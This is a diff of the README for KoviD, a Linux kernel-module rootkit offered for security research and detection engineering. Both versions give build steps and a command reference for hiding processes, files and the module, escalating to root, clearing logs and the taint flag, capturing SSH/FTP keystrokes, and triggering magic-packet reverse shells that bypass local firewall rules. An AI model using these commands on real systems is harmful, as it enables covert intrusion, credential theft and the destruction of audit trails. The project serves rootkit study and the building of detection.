@@ -1,358 +1,290 @@
-![KoviD Logo](./docs/images/logo/kvlogo.jpeg)
+<div align="center">
+  <img src="docs/images/logo/kvlogo.jpeg" alt="KoviD Logo" width="360" />
+</div>
+
+<h1 align="center">KoviD</h1>
+
+<p align="center"><strong>Kernel Offensive Vulnerabilities Investigation &amp; Defense</strong><br>
+An open-source Linux Loadable Kernel Module (LKM) rootkit for security research, detection engineering and education.</p>
+
+<p align="center">
+  <a href="LICENSE"><img src="https://img.shields.io/badge/license-BSD--3--Clause-blue.svg" alt="License"></a>
+  <img src="https://img.shields.io/badge/kernel-4.18%20%E2%80%93%206.x-lightgrey.svg" alt="Kernel versions">
+  <img src="https://img.shields.io/badge/arch-x86__64-orange.svg" alt="Architecture">
+</p>
 
 ---
 
-## ⚠️ IMPORTANT DISCLAIMER - EDUCATIONAL & DEFENSIVE SECURITY RESEARCH ONLY ⚠️
+> [!WARNING]
+> **Educational and defensive security research only.**
+> KoviD is a rootkit. Do not use it on any system you do not own or lack explicit written
+> permission to test. Use it only in isolated lab environments (VMs, containers). Unauthorized
+> use is illegal. The authors are not responsible for misuse or damage.
 
-**This project is strictly for educational purposes and defensive security research.**
+## What is KoviD
 
-### Our Mission
+Rootkits in the wild are closed-source, which leaves defenders working from leaked samples
+and incomplete analysis. KoviD provides a transparent, open implementation of kernel-level
+concealment and access techniques so that researchers, system administrators and students
+can study them, build detection for them, and test defensive tools against them.
 
-Rootkits are typically closed-source threats that operate in shadows, making them difficult to understand and defend against. **KoviD exists to change this paradigm** by providing an open-source implementation that:
+KoviD is a research tool, not an operational offensive product.
 
-- **Empowers security researchers** to understand rootkit techniques in a transparent, controlled environment
-- **Helps system administrators** learn how to detect and defend against real-world threats
-- **Educates students and professionals** about kernel-level security vulnerabilities
-- **Contributes to making Linux more secure** by exposing potential attack vectors for defensive purposes
+## Features
 
-### Why Open Source Rootkit Research Matters
+| Technique | What KoviD does | Research / defense value |
+|---|---|---|
+| Module hiding | Removes the module from `/proc/modules`, sysfs and the kernel module tree; disguises kernel tainting | Allows testing module-listing integrity checks and memory forensics |
+| File & directory hiding | Hooks `filldir`/`filldir64` to hide names by path or by basename anywhere | Exercises cross-view filesystem checks (`ls` vs `stat`, `/proc` vs raw reads) |
+| Ftrace hooking | Intercepts functions and syscalls via ftrace | Demonstrates modern, stable kernel hooking and how to detect it |
+| Hidden tasks | Hides processes and their children; hides them from `ps`, `who`, `w`, `lsmod`, sysrq-t | Provides a realistic target for process-enumeration anomalies |
+| Log & audit evasion | Suppresses hidden-task entries in logs; blocks selected tracing files | Helps design tamper-resistant, centralized logging |
+| Network hiding | Hides connections and backdoor traffic from `ss`, `netstat`, `tcpdump` (libpcap + `recvmsg`) | Enables network cross-verification and egress monitoring tests |
+| Backdoors | Magic-packet triggers spawn Netcat, OpenSSL or Socat sessions; outgoing traffic bypasses local firewall rules | Models covert channels and firewall-evasion testing |
+| Privilege escalation | `echo root > /proc/<PROCNAME>` grants root | Studies access-control bypass and detection |
+| CPU accounting evasion | Hides CPU usage of hidden tasks | Tests resource-accounting and anomaly detection |
+| TTY session logging | Captures keystrokes from SSH/FTP terminal sessions | Informs TTY security review and detection |
+| BPF evasion | Evades detection tools that rely on BPF stack-trace inspection | Hardens BPF-based security monitoring |
+| Taint clearing | Resets the kernel tainted flag after load | Shows the limits of taint-based integrity checks |
+| Base address lookup | Returns the ELF `vm_start` for a PID without `/proc/<pid>/maps` | Informs ASLR bypass analysis and memory-integrity checks |
+| Persistence | Sample persistence via [Volundr](volundr/) (suggested, not required) | Studies boot-time persistence and how to detect it |
 
-Most rootkits in the wild are closed-source, leaving defenders at a disadvantage. By providing an open-source implementation:
-- Security professionals can study real rootkit techniques without reverse-engineering malware
-- Defensive tools can be tested against known rootkit behaviors
-- The security community can collaborate on detection and prevention methods
-- Organizations can prepare their defenses against sophisticated kernel-level threats
+## Requirements
 
-### Legal and Ethical Use Only
+- Linux kernel **4.18 – 6.x** with matching kernel headers (`/lib/modules/$(uname -r)/build`)
+- `x86_64`
+- `gcc`, `make`, `ld`, `as`, `nm`, `uuidgen`
+- `clang` + `libbpf`/`libelf`/`libz` only for the optional eBPF helper (`make build-ebpf`)
 
-**WARNING:** This software is provided for authorized security testing and educational purposes ONLY.
+### Tested kernels
 
-- **DO NOT** use this software on systems you do not own or lack explicit permission to test
-- **DO NOT** use this software for any illegal or malicious purposes
-- **ALWAYS** comply with all applicable laws and regulations in your jurisdiction
-- **REMEMBER:** Unauthorized access to computer systems is illegal and unethical
+| Kernel | Distribution | Compiler |
+|---|---|---|
+| 6.8.0-52-generic | Ubuntu 22.04 | gcc-12 |
+| 5.19.0-41-generic | Ubuntu 22.04 | gcc |
+| 5.15.0-43-generic | Ubuntu 22.04 | gcc-11 |
+| 5.8.0-55-generic | Ubuntu 20.10 | gcc-10 |
+| 5.4.0-89-generic | Ubuntu 18.04.5 | gcc-7 |
+| 4.19.0-18-amd64 | Debian 10 | gcc-8 |
+| 4.18.0-240.22.1.el8_3 | CentOS 8.3 | gcc-8 |
 
-By using this software, you agree to use it responsibly and solely for improving security posture and understanding.
+## Build
 
----
+`PROCNAME` is required and becomes `/proc/<PROCNAME>`; choose a name that cannot be guessed.
 
-## Educational & Research Objectives
-
-KoviD serves as a comprehensive educational platform for:
-
-### For Security Researchers
-- **Analyze rootkit behavior** in a controlled, observable environment
-- **Develop detection signatures** for security tools and IDS/IPS systems
-- **Test defensive solutions** against known rootkit techniques
-- **Research kernel security** vulnerabilities and mitigation strategies
-
-### For System Administrators
-- **Learn to identify** signs of rootkit infection
-- **Understand attack vectors** to better secure production systems
-- **Test incident response** procedures in safe environments
-- **Validate security tools** effectiveness against rootkit techniques
-
-### For Students & Educators
-- **Hands-on learning** about kernel-level security concepts
-- **Practical demonstrations** of theoretical security vulnerabilities
-- **Research projects** on Linux kernel security
-- **Thesis work** on rootkit detection and prevention methods
-
-### How This Helps Improve Linux Security
-1. **Transparency**: Open-source code allows the community to understand threats better
-2. **Collaboration**: Researchers can work together on detection methods
-3. **Innovation**: Drives development of better security tools and kernel hardening
-4. **Preparation**: Helps organizations prepare defenses before encountering real threats
-
----
-
-## 1 - About KoviD Security Research Tool
-
-    KoviD is an open-source Loadable Kernel Module (LKM) security research tool
-    designed to help security professionals understand and defend against rootkit
-    techniques in Linux Kernel version 5 and later.
-
-    This educational tool demonstrates various rootkit capabilities to help defenders:
-    • Understand how rootkits hide from detection systems
-    • Test security monitoring and detection tools
-    • Learn kernel-level security vulnerabilities
-    • Develop better defensive strategies
-
-    Research capabilities demonstrated include:
-    • Module concealment techniques from SysFS
-    • Process hiding mechanisms in proc filesystem
-    • Log manipulation and evasion techniques
-    • CPU usage concealment methods
-    • Privilege escalation vectors
-    • File and directory hiding approaches
-    • Network connection concealment
-
-    By understanding these techniques, security professionals can better protect systems.
-
-
-### 1.1 KoviD impact and influence
-
-`KoviD` has influenced the security‑research community: it is cited in numerous
-papers and analyses, and later tools have adopted technical ideas from it.
-
-#### 1.1.1 Articles and Researches
-
-    • [Phrack magazine](http://phrack.org/issues/71/12.html#article)
-        Where g1inko works on some challenges posed by `KoviD`
-
-    • [Black Hat Arsenal 2025](https://www.youtube.com/watch?v=FKcX-6jReAc)
-        wetw0rk's awesome [Sickle Payload Framework](https://github.com/wetw0rk/Sickle),
-        `KoviD` is deployed without touching the disk!
-
-    • [Sandfly Security](https://sandflysecurity.com/blog/sandfly-5-3-1-new-license-tiers-and-selinux-support)
-        Sandfly Agentless Linux Security and stealth rootkit detection technics
-
-    • [Thalium](https://blog.thalium.re/posts/linux-kernel-rust-module-for-rootkit-detection/)
-        Linux kernel Rust module for rootkit detection
-
-    • [Universite de Bordeaux](https://mastercsi.labri.fr/wp-content/uploads/2025/03/Kovid_Rootkit-Charbonnier_Raphel.pdf)
-        Master SCI KoviD rootkit case-study by Charbonnier Elouan & Raphel Elsa
-
-    • [Phrack magazine](http://phrack.org/issues/71/12.html#article)
-        Where g1inko works on some challenges posed by `KoviD`
-
-    • [Bloo](https://bloo.io/blog/inside-kovid-the-stealthy-linux-kernel-rootkit-threat)
-        Inside KoviD: The Stealthy Linux Kernel Rootkit Threat
-
-#### 1.1.2 Influence on other LKM researches
-
-We also inspire other LKM rootkits, with
-some unique set of features, to name a few:
-
-    • Ftrace disabling call interception
-    • TTY session logging
-    • tainted mask manipulation
-    • Process handling
-    • BPF introspection operations
-    • SysFS entries re-addition - Essential for debugging and development
-
-The APT Down leak contains a rootkit that appears to reuse parts of KoviD,
-notably the SysFS hide/unhide implementation and helper
-routines — see links below.
-
-[ENKI Whitehat](https://www.enki.co.kr/en/media-center/blog/in-depth-analysis-of-the-apt-down-the-north-korea-files-leak)
-
-[APT Down - The North Korea Files, leak](https://phrack.org/issues/72/7_md)
-
-
-A number of public‑domain projects have drawn inspiration from KoviD.
-In some cases developers adapted concepts or reused small,
-code fragments recreate features that were distinctive to our project:
-
-[blackbox-ave](https://github.com/Yuragy/blackbox-ave)
-
-[basilisk rootkit](https://github.com/lil-skelly/basilisk)
-
-[Singularity rootkit](https://github.com/MatheuZSecurity/Singularity)
-
-
-### 1.2 Build from source
-
-We propose building it via `docker`, e.g.:
-
-```
-$ docker build --build-arg BASE_UBUNTU_VERSION=20.04 --build-arg UBUNTU_KERNEL_VERSION=5.15.0-43-generic -t kovid-builder .
+```bash
+make PROCNAME=<procname>
 ```
 
-For more info, check out `docs/Automated-Build-With-Docker.md`.
+The build prints the generated keys and usage commands. Save them — **the keys are regenerated
+on every `make` invocation** (unless `TEST_ENV=1`), so the printed keys only match the module
+built by that command.
 
-### 1.3 Mostly tested against
+```text
+Cryptographic Keys (save these!):
+  Backdoor KEY: ...
+  Unhide KEY: ...
+  Proc toggle KEY: ...
+```
 
-    6.x: Linux 6.8.0-52-generic #53~22.04.1-Ubuntu SMP PREEMPT_DYNAMIC x86_64 x86_64 x86_64 GNU/Linux
-    gcc-12 (Ubuntu 12.3.0-1ubuntu1~22.04) 12.3.0
+### Build options
 
-    5.x: Ubuntu 22.04.1 LTS
-    Linux hash-virtual-machine 5.19.0-41-generic #42~22.04.1-Ubuntu SMP PREEMPT_DYNAMIC
-    UTC 2 x86_64 x86_64 x86_64 GNU/Linux
+| Variable | Default | Description |
+|---|---|---|
+| `PROCNAME` | *(required)* | Name of the `/proc/<name>` interface |
+| `OBJNAME` | `kovid` | Module name (`kovid.ko`) |
+| `DEPLOY` | _(unset)_ | Release build: disables debug logging and syslog ring buffer, hides the module at load and clears syslog |
+| `TEST_ENV` | _(unset)_ | Fixed keys and `PRCTIMEOUT=120` for the test suite |
+| `PRCTIMEOUT` | `1200` | Seconds before the `/proc` interface removes itself after the last command |
+| `OBFUSCATE` | _(unset)_ | Obfuscation build using `gcc-12` — see [docs/ObfuscateKoviD.md](docs/ObfuscateKoviD.md) |
 
-    5.x: Linux Standard-PC-Q35-ICH9-2009 5.15.0-43-generic #46-Ubuntu
-    SMP x86_64 x86_64 x86_64 GNU/Linux
+### Make targets
 
-    5.x: Ubuntu 22.04 LTS
-    Linux 5.15.0-43-generic #46-Ubuntu SMP Tue Jul 12 10:30:17 UTC 2022 x86_64 x86_64 x86_64 GNU/Linux
-    gcc (Ubuntu 11.2.0-19ubuntu1) 11.2.0
+| Target | Description |
+|---|---|
+| `all` | Build `kovid.ko` |
+| `build-ebpf` | Build the eBPF helper (`tools/ebpf/ebpf-kovid`) |
+| `install-ebpf` | Build and install the eBPF helper under `/usr/bin/<key>/` |
+| `persist` | Assemble the persistence payload used by Volundr |
+| `strip` | Strip debug symbols from `kovid.ko` |
+| `clang-format` | Format `src/*` and `tools/ebpf/*` with `clang-format-18` |
+| `reset-auto` | Reset auto-generated keys in source files |
+| `clean` | Reset auto keys and clean kernel build artifacts |
+| `tags` | Generate ctags |
 
-    5.x: Ubuntu 20.10
-    Linux ubuntu 5.8.0-55-generic #62-Ubuntu SMP Tue Jun 1 08:21:18 UTC 2021 x86_64 x86_64 x86_64 GNU/Linux
-    gcc (Ubuntu 10.3.0-1ubuntu1~20.10) 10.3.0
+### Docker build
 
-    5.x: Ubuntu 18.04.5 LTS
-    Linux ubuntu 5.4.0-89-generic #100~18.04.1-Ubuntu SMP Wed Sep 29 10:59:42 UTC 2021 x86_64 x86_64 x86_64 GNU/Linux
-    gcc (Ubuntu 7.5.0-3ubuntu1~18.04) 7.5.0
+A `Dockerfile` is provided for building against a specific Ubuntu kernel:
 
-    4.x: Debian GNU/Linux 10
-    Linux debian10teste 4.19.0-18-amd64 #1 SMP Debian 4.19.208-1 (2021-09-29) x86_64 GNU/Linux
-    gcc (Debian 8.3.0-6) 8.3.0
+```bash
+docker build --build-arg BASE_UBUNTU_VERSION=20.04 \
+             --build-arg UBUNTU_KERNEL_VERSION=5.15.0-43-generic \
+             -t kovid-builder .
+```
 
-    4.x: CentOS Linux release 8.3.2011
-    4.18.0-240.22.1.el8_3.x86_64 #1 SMP Thu Apr 8 19:01:30 UTC 2021 x86_64 x86_64 x86_64 GNU/Linux
-    gcc (GCC) 8.3.1 20191121 (Red Hat 8.3.1-5)
+## Quick start
 
+```bash
+# Load (DEBUG build: module stays visible until hide-lkm)
+sudo insmod ./kovid.ko
 
-## 2 - Features
+# Toggle the /proc UI on/off with the Proc toggle KEY from the build output
+rm -f <Proc toggle KEY>
 
-### 2.1 Hide itself (module)
+# /proc/<PROCNAME> now exists for PRCTIMEOUT seconds (timer resets on each command)
 
-    KoviD hides itself, making it challenging to detect. It customizes kernel
-    code to evade anti-rootkit detectors and disappears
-    from /sys/module listings.
+# Command status output is off by default; enable it
+echo output-enable > /proc/<PROCNAME> && cat /proc/<PROCNAME>
+# 1
 
-### 2.2 Hide files and directories
+# Examples
+echo root > /proc/<PROCNAME> && cat /proc/<PROCNAME>     # escalate to root -> 0
+echo <PID> > /proc/<PROCNAME>                             # hide a task -> 0
+echo hide-file=/tmp/secret > /proc/<PROCNAME> && cat /proc/<PROCNAME>
 
-    KoviD hides files and directories effectively by hijacking filldir and
-    filldir64 kernel functions, significantly simplifying the process.
+sudo rmmod kovid
+```
 
-### 2.3 Function and syscall hijacking: Ftrace
+The `/proc` interface removes itself when the timeout expires; run the `rm -f <key>` command
+again to re-enable it. With output enabled, commands queue a status code (0 on success) which
+is returned by the next `cat`. `echo output-disable > /proc/<PROCNAME>` turns it off again.
 
-    KoviD leverages Ftrace, a legitimate method for
-    function and syscall hijacking in Kernel v5+.
-    This approach offers greater stability compared
-    to traditional hooking techniques.
+In `DEPLOY=1` builds the module hides itself on load; use `echo unhide-lkm=<Unhide KEY>` to
+restore it before `rmmod`.
 
-### 2.4 Backdoors
+## Command reference
 
-    KoviD incorporates popular and reliable methods for backdooring systems,
-    such as port-knocking with custom packets.
-    These open connections to Netcat, OpenSSL, and Socat sessions.
+All commands are written to `/proc/<PROCNAME>` as text: `echo '<command>' > /proc/<PROCNAME>`.
+The table below is the complete reference for this branch; use `cat /proc/<PROCNAME>` to read
+output.
 
-### 2.5 Firewall Evasion
+### Files and directories
 
-    KoviD sends magic packets and establishes reverse shell connections.
-    These packets trigger netfilter hooks and instruct KoviD to create a
-    reverse shell connection. These outgoing packets bypass iptables rules,
-    ensuring effective evasion.
+| Command | Description |
+|---|---|
+| `hide-file=<path>` | Hide a file by path |
+| `hide-directory=<path>` | Hide a directory by path |
+| `hide-file-anywhere=<name>` | Hide a file or directory by name, in any location |
+| `unhide-file=<name>` | Unhide a file |
+| `unhide-directory=<name>` | Unhide a directory |
+| `list-hidden-files` | List active hidden files and directories |
 
-### 2.6 Tasks
+### Tasks and network
 
-    Hiding processes is a crucial feature, giving KoviD the
-    ability to run undetected. It provides full support for
-    children processes, ensuring that no hanging processes are left behind.
+| Command | Description |
+|---|---|
+| `<PID>` | Hide a task (numeric PID alone) |
+| `hide-task-backdoor=<PID>` | Hide a task and its backdoor connection |
+| `rename-task=<PID,newname>` | Rename a running task or thread |
+| `signal-task-stop=<PID>` | Send `SIGSTOP` to a hidden task |
+| `signal-task-cont=<PID>` | Send `SIGCONT` to a hidden task |
+| `signal-task-kill=<PID>` | Send `SIGKILL` to a hidden task |
+| `list-hidden-tasks` | List active hidden tasks |
+| `list-all-tasks` | Log all tasks to `dmesg` (DEBUG builds) |
+| `list-backdoor` | List active backdoor connections |
 
-### 2.7 Logs
+### Module
 
-    KoviD's hidden tasks result in missing logs, making it
-    even more challenging for administrators to detect its
-    presence. It eliminates logs generated by userland tools
-    like w, lsmod, ps, who, ls.
+| Command | Description |
+|---|---|
+| `hide-lkm` | Hide the KoviD module |
+| `unhide-lkm=<KEY>` | Unhide the KoviD module (Unhide KEY from build output) |
 
-### 2.8 TCP/UDP logs
+### Miscellaneous
 
-    KoviD hides network connections and manipulates network logs
-    to maintain stealth for back-doors. Libpcap+recvmsg.
-	(ss, tcpdump, netstat...)
+| Command | Description |
+|---|---|
+| `root` | Escalate the calling task to root |
+| `base-address=<PID>` | Return the ELF `vm_start` of a running task |
+| `journal-flush` | Flush the systemd journal |
+| `syslog-clear` | Clear the kernel ring buffer (`dmesg`) |
+| `taint-clear` | Clear the kernel tainted flag |
+| `output-enable` | Enable command status output (returns 1) |
+| `output-disable` | Disable command status output (returns 0) |
 
-### 2.9 r00t
+### Debug commands (DEBUG builds only)
 
-    Gain root privileges easily with kill -SIGCONT 666.
+| Command | Description |
+|---|---|
+| `get-bdkey` | Return the backdoor key |
+| `get-unhidekey` | Return the module unhide key |
+| `bin-test` | Queue a test binary payload (used by the native test suite) |
 
-### 2.10 CPU - hiding/mining
+## Backdoors
 
-    KoviD hides CPU consumption, making its processes invisible
-    as heavy consumers. However, be cautious not to max out the CPU,
-    as this can lead to unusual usage patterns.
+Magic-packet triggers and the matching listeners are documented in
+[scripts/bdclient.sh](scripts/bdclient.sh):
 
-### 2.11 Persistence
+| Port | Session |
+|---|---|
+| 80 | Netcat |
+| 443 | OpenSSL (`s_client`/`s_server`) |
+| 444 | Socat (`OPENSSL:<ip>:<port>`) |
+| 445 | Socat with tty output |
 
-    KoviD offers persistence via Volundr. It can infect executables,
-    like SSHD, to ensure KoviD loads on reboot. You can also use your
-    preferred tool, Volundr use here is just a suggestion.
+A connection is triggered by sending a TCP packet with `FIN,URG,ACK` flags to the port above
+from the source port that the reverse session should connect back to. Outgoing packets from
+the backdoor bypass local netfilter rules.
 
-### 2.12 Base address
+## Persistence
 
-    KoviD allows for the retrieval of base addresses of other executables
-    without needing to open /proc/<pid>/maps.
+Persistence is provided as an example through [Volundr](volundr/) (`make persist` builds the
+payload). Any other persistence mechanism can be used; Volundr is a suggestion, not a
+requirement.
 
-### 2.13 BPF
+## Testing
 
-    KoviD can evade few anti-rootkit tools that rely on BPF
-    (Berkeley Packet Filter) for detecting rootkits.
+The test suite is driven by CMake and lit; see [docs/TestFeatures.md](docs/TestFeatures.md).
 
-    Tested against:
-        https://github.com/pathtofile/bpf-hookdetect.git
+```bash
+make PROCNAME="myprocname" TEST_ENV=1
+mkdir -p build && cd build
+cmake ../ -DCMAKE_C_COMPILER=gcc -DLLVM_DIR=/usr/lib/llvm-18/cmake
+make            # copies kovid.ko into the build directory
+make check-kovid
+```
 
-### 2.14 Tainted
+`TEST_ENV=1` uses fixed keys (`2`, `3`, `deadbeef`, ...) and `PRCTIMEOUT=120`. Native tests
+need root and load the module; run them on a disposable VM.
 
-    $ sudo insmod ./kovid.ko
-    $ cat /proc/sys/kernel/tainted
-    0
+## Documentation
 
-## 3 - Usage
+| Document | Contents |
+|---|---|
+| [docs/UserGuide.md](docs/UserGuide.md) | Step-by-step build and load walkthrough |
+| [docs/Cheatsheet-UI-interface.md](docs/Cheatsheet-UI-interface.md) | `/proc` UI cheat sheet |
+| [docs/ObfuscateKoviD.md](docs/ObfuscateKoviD.md) | Obfuscation build |
+| [docs/TestFeatures.md](docs/TestFeatures.md) | Test environment and suites |
+| [docs/ReleaseProcess.md](docs/ReleaseProcess.md) | Release checklist |
 
-    Before compiling and loading KoviD, edit the Makefile to choose a unique
-    name for /proc/<name>. Compile and load KoviD using sudo insmod kovid.
-    Ensure the chosen name for /proc/<name> is not easily predictable.
+## Research and influence
 
-### 3.1 /proc/<name> interface
+KoviD is referenced by papers, talks and tools in the Linux security community:
 
-    To enable the /proc/mytest interface, use the command:
-    $ kill -SIGCONT 31337.
-    The interface will disable itself after 120 seconds and can be
-    reactivated using the same command.
+- [Phrack #71](http://phrack.org/issues/71/12.html#article) — g1inko works through challenges posed by KoviD
+- [Black Hat Arsenal 2025](https://www.youtube.com/watch?v=FKcX-6jReAc) — wetw0rk's [Sickle](https://github.com/wetw0rk/Sickle) payload framework deploys KoviD without touching disk
+- [Sandfly Security](https://sandflysecurity.com/blog/sandfly-5-3-1-new-license-tiers-and-selinux-support) — agentless Linux rootkit detection
+- [Thalium](https://blog.thalium.re/posts/linux-kernel-rust-module-for-rootkit-detection/) — Linux kernel Rust module for rootkit detection
+- [Université de Bordeaux](https://mastercsi.labri.fr/wp-content/uploads/2025/03/Kovid_Rootkit-Charbonnier_Raphel.pdf) — master's case study by Charbonnier Elouan and Raphel Elsa
+- [Bloo](https://bloo.io/blog/inside-kovid-the-stealthy-linux-kernel-rootkit-threat) — "Inside KoviD: The Stealthy Linux Kernel Rootkit Threat"
 
-### 3.2 Command retcode
+Projects that drew inspiration from KoviD or reuse techniques from it:
 
-	Some commands can return a status code.
-	Enable status code:
-		$ echo output-enable >/proc/mytest
-		$ cat /proc/mytest
-		1
-		$ echo output-disable >/proc/mytest
-		$ cat /proc/mytest
-		0
+- [blackbox-ave](https://github.com/Yuragy/blackbox-ave)
+- [basilisk rootkit](https://github.com/lil-skelly/basilisk)
+- [Singularity rootkit](https://github.com/MatheuZSecurity/Singularity)
 
-		0 disabled
-		1 enabled
+The APT Down leak contains a rootkit that appears to reuse KoviD's sysfs hide/unhide
+implementation and helpers: [ENKI analysis](https://www.enki.co.kr/en/media-center/blog/in-depth-analysis-of-the-apt-down-the-north-korea-files-leak) ·
+[APT Down — The North Korea Files (Phrack #72)](https://phrack.org/issues/72/7_md).
 
-	Command example after output-enable:
-		$ echo hide-lkm >/proc/mytest
-		$ cat /proc/mytest
-		0
+## Contributing
 
-### 3.3 Tasks
+Improvements to detection, documentation, kernel compatibility and code clarity are welcome —
+see [CONTRIBUTING.md](CONTRIBUTING.md). Run `make clang-format` before opening a pull request
+and make sure the test suite passes.
 
-    You can hide/unhide processes using the /proc/mytest interface.
-    For example, to hide a task, run: $ echo 14886 >/proc/mytest.
-    If a task is a backdoor that needs tcp hiding, run:
-        $ echo hide-task-backdoor=<pid> >/proc/mytest
-    Unhiding is the same as for regular tasks:
-        $ echo "<PID>" >/proc/mytest
+## License
 
-### 3.4 Hide module
-
-    To hide the KoviD module, use the command: `$ echo hide-lkm >/proc/mytest`.
-    In release mode, the module is hidden by default,
-    and a key can be displayed by running `$ cat /proc/mytest`.
-
-### 3.5 Hide/unhide/list files and directories
-
-    To hide a file or directory, use:
-    $ echo hide-file=/tmp/README.txt >/proc/mytest
-    To unhide, use:
-    $ echo unhide-file=README.txt >/proc/mytest
-    You can list hidden files
-    and directory names with:
-    $ echo list-hidden-file >/proc/mytest.
-
-### 3.6 SSH/FTP TTY sniffer
-
-    KoviD can snoop SSH sessions via tty keystrokes and steal passwords
-    and commands effectively.
-
-### 3.7 Backdoors
-
-    For instructions, run 'scripts/bdclient.sh' and a help list is displayed.
-
-## 4 - Bugs
-
-    As with any software, KoviD may have bugs.
-    If you encounter issues or oopses, please report them in detail for
-    potential fixes. Test KoviD extensively, preferably in a VM that
-    mimics the target environment.
-
-    Disclaimer: The use of KoviD in a real target is discouraged
-
+Released under the [BSD 3-Clause License](LICENSE). The kernel module declares
+`Dual BSD/GPL` so it can use GPL-only kernel symbols.
